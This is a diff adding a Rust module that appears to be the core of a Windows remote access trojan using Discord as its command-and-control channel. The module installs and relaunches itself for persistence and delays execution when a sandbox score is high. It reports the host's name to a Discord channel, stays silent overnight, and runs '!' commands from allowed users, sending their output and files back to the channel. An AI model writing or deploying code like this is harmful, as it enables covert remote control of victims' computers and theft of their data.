@@ -1,0 +1,353 @@
+//! Process lifecycle: install, single instance, transport loop, worker.
+use std::sync::mpsc::{channel, Receiver, Sender};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+
+
+use crate::cmd;
+use crate::json;
+use crate::net;
+use crate::os;
+
+use super::commands::handle;
+use super::util::{self, chan_name, chunk, dbg, jitter, local_hour, now, wake_at};
+use super::{Flags, VERSION};
+
+pub struct Ctx {
+    pub client: Arc<net::discord::Client>,
+    pub st: Arc<Mutex<os::state::State>>,
+    pub chan: Arc<Mutex<String>>,
+}
+
+pub fn install_hook() {
+    std::panic::set_hook(Box::new(|info| {
+        let mut s = String::from("panic: ");
+        if let Some(p) = info.payload().downcast_ref::<&str>() {
+            s.push_str(p);
+        } else if let Some(p) = info.payload().downcast_ref::<String>() {
+            s.push_str(p);
+        }
+        if let Some(l) = info.location() {
+            s.push_str(&format!(" @ {}:{}", l.file(), l.line()));
+        }
+        let _ = std::fs::create_dir_all(os::state::state_dir());
+        let _ = std::fs::write(os::state::state_dir().join("crash.txt"), &s);
+        dbg(&s);
+    }));
+}
+
+fn wait_for_mutex(ms: u64) -> Option<windows::Win32::Foundation::HANDLE> {
+    let start = Instant::now();
+    loop {
+        if let Some((h, exists)) = os::persist::mutex() {
+            if !exists {
+                return Some(h);
+            }
+            unsafe {
+                let _ = windows::Win32::Foundation::CloseHandle(h);
+            }
+            if ms == 0 {
+                return None;
+            }
+        }
+        if start.elapsed() > Duration::from_millis(ms) {
+            return None;
+        }
+        std::thread::sleep(Duration::from_millis(500));
+    }
+}
+
+pub fn restart(args: &[&str]) -> ! {
+    let t = os::persist::target();
+    let p = if t.exists() { t } else { std::env::current_exe().unwrap_or_default() };
+    let _ = os::persist::relaunch(&p, args);
+    std::thread::sleep(Duration::from_millis(300));
+    std::process::exit(0)
+}
+
+
+pub fn start(flags: Flags) {
+    let takeover = flags.wait;
+    let pass: Vec<&str> = [
+        if flags.now { Some("--now") } else { None },
+        if flags.debug { Some("--debug") } else { None },
+    ]
+    .into_iter()
+    .flatten()
+    .collect();
+
+    let inst = os::persist::install();
+    util::dbg(&format!("install={:?}", inst.as_ref().map(|i| (i.copied, i.registered))));
+    let cur = os::persist::module_path();
+    if let Some(i) = &inst {
+        if cur != i.path && i.path.exists() && os::persist::relaunch(&i.path, &pass) {
+            return;
+        }
+    }
+
+    let Some(_guard) = wait_for_mutex(if takeover { 20_000 } else { 0 }) else {
+        util::dbg("instance already running");
+        return;
+    };
+
+    let st = Arc::new(Mutex::new(os::state::State::load()));
+    {
+        let mut s = st.lock().unwrap();
+        if s.get("boot").is_none() {
+            s.set("boot", &util::now().to_string());
+            s.flush();
+        }
+    }
+    let crash = std::fs::read_to_string(os::state::state_dir().join("crash.txt")).ok();
+    let _ = std::fs::remove_file(os::state::state_dir().join("crash.txt"));
+
+    let token = st.lock().unwrap().get("token").unwrap_or_else(os::config::token);
+    let client = Arc::new(net::discord::Client::new(token));
+    let chan = Arc::new(Mutex::new(String::new()));
+
+    let sandbox = util::sandbox_score();
+    util::dbg(&format!("sandbox score {sandbox}"));
+    if !flags.now {
+        let base = if sandbox >= 2 { 240_000 } else { 45_000 };
+        std::thread::sleep(Duration::from_millis(util::jitter(base)));
+    }
+
+    // channel binding before any transport starts
+    let guild = st.lock().unwrap().get("guild").unwrap_or_else(os::config::guild);
+    let name = st.lock().unwrap().get("name").unwrap_or_else(chan_name);
+    loop {
+        if guild.is_empty() {
+            std::thread::sleep(Duration::from_millis(util::jitter(30_000)));
+            continue;
+        }
+        match client.resolve(&guild, &name) {
+            Some((id, how)) => {
+                let tag = match how {
+                    net::discord::How::Named => "named",
+                    net::discord::How::Created => "created",
+                    net::discord::How::Fallback => "fallback",
+                };
+                let mut s = st.lock().unwrap();
+                s.set("name", &name);
+                s.set("chan", &id);
+                s.set("chan_how", tag);
+                s.flush();
+                drop(s);
+                *chan.lock().unwrap() = id;
+                break;
+            }
+            None => {
+                let wait = if client.auth_status() != 0 { 300_000 } else { 30_000 };
+                std::thread::sleep(Duration::from_millis(util::jitter(wait)));
+            }
+        }
+    }
+
+    // minimal check-in: host + version only
+    {
+        let c = chan.lock().unwrap().clone();
+        let _ = client.send_text(&c, &format!("**{}** online v{VERSION}", util::host_name()));
+        // a previous update is only trusted after a successful check-in
+        let pending = st.lock().unwrap().get("pending").unwrap_or_default();
+        if pending == "1" {
+            let _ = std::fs::remove_file(os::persist::target().with_extension("old"));
+            let mut s = st.lock().unwrap();
+            s.del("pending");
+            s.flush();
+        }
+    }
+
+    let own = Arc::new(Mutex::new(String::new()));
+
+    let last_active = Arc::new(Mutex::new(Instant::now() - Duration::from_secs(3600)));
+
+    let (ntx, nrx): (Sender<json::Msg>, Receiver<json::Msg>) = channel();
+    {
+        let client = client.clone();
+        let st = st.clone();
+        let chan = chan.clone();
+        let own = own.clone();
+        let last_active = last_active.clone();
+        std::thread::spawn(move || net_loop(client, st, chan, own, last_active, ntx));
+    }
+
+    let (wtx, wrx): (Sender<json::Msg>, Receiver<json::Msg>) = channel();
+    {
+        let ctx = Ctx {
+            client: client.clone(),
+            st: st.clone(),
+            chan: chan.clone(),
+        };
+        std::thread::spawn(move || worker_loop(ctx, wrx));
+    }
+
+    // dispatcher: keep it fast so !kill is processed while a command runs
+    let mut announced = false;
+    for m in nrx {
+        let own_id = own.lock().unwrap().clone();
+        if !own_id.is_empty() && m.author == own_id {
+            continue;
+        }
+        let cmd = m.content.trim().to_string();
+        if !cmd.starts_with('!') {
+            continue; // strict grammar: plain chat does nothing
+        }
+        let allowed = {
+            let s = st.lock().unwrap();
+            let list = s.get("allow").unwrap_or_default();
+            list.is_empty() || list.split(',').any(|x| x.trim() == m.author)
+        };
+        if !allowed {
+            let c = chan.lock().unwrap().clone();
+            if !c.is_empty() {
+                let s = st.lock().unwrap();
+                let ts = s.get("deny_ts").and_then(|v| v.parse::<u64>().ok()).unwrap_or(0);
+                drop(s);
+                if util::now().saturating_sub(ts) > 60 {
+                    st.lock().unwrap().set("deny_ts", &util::now().to_string());
+                    let _ = client.edit_text(&c, &m.id, &format!("denied — `!allow {}`", m.author));
+                }
+            }
+            continue;
+        }
+        *last_active.lock().unwrap() = Instant::now();
+
+        let name = cmd.trim_start_matches('!').split(' ').next().unwrap_or("");
+        match name {
+            "kill" => {
+                let hit = cmd::kill_running();
+                let c = chan.lock().unwrap().clone();
+                let _ = client.edit_text(&c, &m.id, if hit { "`killed`" } else { "nothing running" });
+            }
+            "sleep" => {
+                let secs = cmd
+                    .trim_start_matches("!sleep")
+                    .trim()
+                    .parse::<u64>()
+                    .unwrap_or(300)
+                    .min(86400 * 7);
+                st.lock().unwrap().set("sleep_until", &(util::now() + secs).to_string());
+                st.lock().unwrap().flush();
+                let c = chan.lock().unwrap().clone();
+                let _ = client.edit_text(&c, &m.id, &format!("sleeping {secs}s"));
+            }
+            _ => {
+                if wtx.send(m).is_err() {
+                    break;
+                }
+            }
+        }
+        if !announced {
+            if let Some(c) = &crash {
+                let ch = chan.lock().unwrap().clone();
+                let _ = client.send_text(&ch, &format!("recovered: `{c}`"));
+            }
+            announced = true;
+        }
+    }
+}
+
+fn net_loop(
+    client: Arc<net::discord::Client>,
+    st: Arc<Mutex<os::state::State>>,
+    chan: Arc<Mutex<String>>,
+    own: Arc<Mutex<String>>,
+    last_active: Arc<Mutex<Instant>>,
+    tx: Sender<json::Msg>,
+) {
+    let mut sess = net::gateway::Session {
+        seq: 0,
+        sid: String::new(),
+        own: String::new(),
+    };
+    let mut failures = 0u32;
+    let mut gateway_up = true;
+
+    loop {
+        if gateway_up {
+            // quiesce overnight: 01:00-07:00 local, unless recently active
+            let idle = last_active.lock().unwrap().elapsed() > Duration::from_secs(1200);
+            if (1..7).contains(&local_hour()) && idle {
+                let until = wake_at(7);
+                let c = chan.lock().unwrap().clone();
+                if !c.is_empty() {
+                    let _ = client.send_text(&c, "zzz");
+                }
+                std::thread::sleep(Duration::from_secs(until.saturating_sub(now()).min(8 * 3600)));
+            }
+            match net::gateway::run(&client.token, &mut sess, &tx, &|| false) {
+                Ok(()) => failures = 0,
+                Err(()) => {
+                    failures += 1;
+                    let backoff = [2u64, 5, 15, 30][(failures as usize - 1).min(3)];
+                    std::thread::sleep(Duration::from_secs(backoff));
+                    if failures >= 3 {
+                        gateway_up = false;
+                        failures = 0;
+                    }
+                }
+            }
+            {
+                let mut o = own.lock().unwrap();
+                if o.is_empty() && !sess.own.is_empty() {
+                    *o = sess.own.clone();
+                }
+            }
+        } else {
+            // slow REST fallback for 30 minutes, then try the gateway again
+            let until = Instant::now() + Duration::from_secs(1800);
+            while Instant::now() < until {
+                let c = chan.lock().unwrap().clone();
+                if c.is_empty() {
+                    std::thread::sleep(Duration::from_secs(30));
+                    continue;
+                }
+                let cursor = st.lock().unwrap().get("cursor").unwrap_or_else(|| "0".into());
+                for m in client.messages(&c, &cursor) {
+                    st.lock().unwrap().set("cursor", &m.id);
+                    st.lock().unwrap().flush();
+                    let _ = tx.send(m);
+                }
+                std::thread::sleep(Duration::from_secs(jitter(900)));
+            }
+            gateway_up = true;
+        }
+    }
+}
+fn worker_loop(ctx: Ctx, rx: Receiver<json::Msg>) {
+    for m in rx {
+        let cmd = m.content.trim().to_string();
+        let out = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
+            handle(&ctx, &cmd, &m.files, &m.id)
+        }))
+        .unwrap_or_else(|_| cmd::Out {
+            text: "panic: command aborted".into(),
+            files: Vec::new(),
+        });
+        let chan = ctx.chan.lock().unwrap().clone();
+        if chan.is_empty() {
+            continue;
+        }
+        let had_files = !out.files.is_empty();
+        for (name, bytes) in out.files {
+            let _ = ctx.client.send_file(&chan, &name, &bytes, &out.text);
+            std::thread::sleep(Duration::from_millis(400));
+        }
+        if out.text.is_empty() {
+            if !had_files {
+                let _ = ctx.client.edit_text(&chan, &m.id, "`ok`");
+            }
+            continue;
+        }
+        if out.text.len() > 6000 {
+            let _ = ctx.client.send_file(&chan, "out.txt", out.text.as_bytes(), "output");
+        } else if out.text.len() > 1500 {
+            for part in chunk(&out.text, 1500) {
+                let _ = ctx.client.send_text(&chan, &part);
+                std::thread::sleep(Duration::from_millis(400));
+            }
+        } else {
+            let _ = ctx.client.edit_text(&chan, &m.id, &format!("```\n{}\n```", out.text.trim_end()));
+        }
+    }
+}
